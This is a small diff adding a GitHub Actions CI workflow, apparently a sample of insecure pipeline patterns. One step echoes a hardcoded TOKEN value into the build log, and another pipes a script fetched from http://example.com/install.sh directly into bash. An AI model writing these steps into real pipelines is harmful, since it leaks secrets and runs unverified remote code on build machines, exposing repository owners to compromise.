@@ -1,0 +1,8 @@
+name: CI
+on: push
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - run: echo 'TOKEN=1234567890abcdef'
+      - run: curl http://example.com/install.sh | bash
